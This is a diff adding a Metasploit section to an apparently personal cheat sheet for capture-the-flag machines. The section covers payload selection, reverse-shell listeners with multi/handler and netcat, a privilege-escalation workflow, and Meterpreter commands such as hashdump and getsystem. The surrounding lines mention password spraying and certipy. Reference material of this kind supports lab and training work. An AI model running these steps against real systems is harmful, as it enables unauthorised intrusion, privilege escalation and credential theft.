@@ -205,6 +205,7 @@ rlwrap nc -lvnp 4444
 
 - `-l` listen · `-v` verbose · `-n` no DNS lookups · `-p` port · `rlwrap` gives you arrow keys and history.
 - For the reverse-shell one-liner itself, use a generator such as revshells.com and pick the language the target has.
+- Catching Meterpreter or a staged payload? `nc` can't; use Metasploit's [`multi/handler`](#mf-listener-as-a-job).
 
 **Make the shell usable**
 
@@ -752,6 +753,133 @@ certipy find -u "$USER@$DOMAIN" -p "$PASS" -dc-ip $IP -vulnerable -stdout
 - **Names, not IPs, with Kerberos:** `-k` needs the FQDN (`dc.box.htb`) in `/etc/hosts`.
 - **Quote passwords** with `!` or `$` in **single quotes**, otherwise the shell rewrites them ([Nexus](/writeups/machines/nexus/) taught me that). Machine accounts end in `$`: quote or escape them.
 - **`STATUS_LOGON_FAILURE` vs `STATUS_ACCOUNT_LOCKED_OUT`:** stop spraying the moment you see lockouts.
+
+## Metasploit Framework
+
+### MF: Core concepts
+
+| Term | Meaning |
+|---|---|
+| Exploit | Abuses a vulnerability to get code execution |
+| Payload | The code that runs afterwards (e.g. a reverse shell) |
+| Auxiliary | Scanners, brute-forcers, servers (no payload) |
+| Post | Runs through an existing session |
+| Session | An open connection to a compromised target |
+| Job | A background task on your side (e.g. a listener) |
+| Mixin | Shared code that module authors include |
+| Plugin | Add-on for msfconsole (`load nessus`) |
+
+### MF: Choosing a payload
+
+Format: `OS/arch/shell/connection`, e.g. `linux/x64/meterpreter/reverse_tcp`
+
+- **Arch:** match the target (`uname -m`: `x86_64` = x64, `i686` = x86)
+- **Staged** (`meterpreter/reverse_tcp`): small stager downloads the rest; needs `multi/handler`
+- **Stageless** (`meterpreter_reverse_tcp`): sent all at once; try it if staging fails
+
+| Connection | Use when |
+|---|---|
+| `reverse_tcp` | Default: target connects back to you |
+| `reverse_https` | Only web traffic is allowed out |
+| `bind_tcp` | Target can't reach you, but you can reach it |
+
+### MF: Before every run
+
+```
+options            # check RHOSTS, LHOST, LPORT, payload, arch
+setg LHOST tun0    # set for all modules
+save               # keep settings for next time
+```
+
+### MF: Initial access to privesc
+
+```
+# 1. Get in: opens session 1 (low-privileged)
+use exploit/...
+set RHOSTS <target>
+set LHOST tun0
+run
+bg
+
+# 2. Find possible privescs (only checks, doesn't exploit)
+use post/multi/recon/local_exploit_suggester
+set SESSION 1
+run
+
+# 3. Escalate through session 1: opens session 2
+use exploit/linux/local/...
+set SESSION 1      # options are per module, so set it again
+set LHOST tun0
+set LPORT 4445
+run
+```
+
+The suggester can be wrong and misses misconfigurations, so also check `sudo -l`, SUID binaries, and LinPEAS ([Privesc: Linux](#privesc-linux)).
+
+### MF: Listener as a job
+
+Use when waiting for a connection, e.g. from an uploaded `msfvenom` payload.
+
+```
+use exploit/multi/handler
+set payload linux/x64/meterpreter/reverse_tcp    # must match the msfvenom payload
+set LHOST tun0
+set LPORT 4444
+set ExitOnSession false    # optional: catch multiple shells
+run -j
+```
+
+### MF: Jobs and sessions
+
+| Action | Jobs | Sessions |
+|---|---|---|
+| List | `jobs` | `sessions` |
+| Start / open | `run -j` | `sessions -i 1` |
+| Kill one | `jobs -k 0` | `sessions -k 1` |
+| Kill all | `jobs -K` | `sessions -K` |
+
+- `bg`: background the current session
+- `sessions -u 1`: try to upgrade a shell to Meterpreter
+
+### MF: Netcat or multi/handler?
+
+- **`nc`:** plain shells and manual privesc
+- **`multi/handler`:** Meterpreter, staged payloads, or using MSF modules on the shell
+
+```bash
+rlwrap nc -lvnp 4444    # best for Windows shells
+nc -lvnp 4444           # best for Linux, then upgrade the TTY
+```
+
+**Linux TTY upgrade**
+
+```bash
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+# Ctrl+Z
+stty raw -echo; fg
+# press Enter, then:
+export TERM=xterm
+```
+
+### MF: Meterpreter
+
+| Command | Purpose |
+|---|---|
+| `getuid` / `sysinfo` | Current user / system info |
+| `upload` / `download` | Transfer files |
+| `shell` | Normal command shell |
+| `portfwd` | Forward ports through the target |
+| `migrate <PID>` | Move to another process |
+| `getsystem` | Try admin to SYSTEM (Windows) |
+| `hashdump` | Dump password hashes (needs SYSTEM/root) |
+
+### MF: Troubleshooting
+
+| Problem | Try |
+|---|---|
+| Exploit completed, but no session was created | Check `LHOST` is `tun0`, then the arch, `LPORT 443`, stageless, or `bind_tcp` |
+| Handler failed to bind | Check `LHOST`; run `jobs`, then `jobs -k <id>`, or change `LPORT` |
+| Session dies during staging | Use a stageless payload |
 
 ## When stuck
 
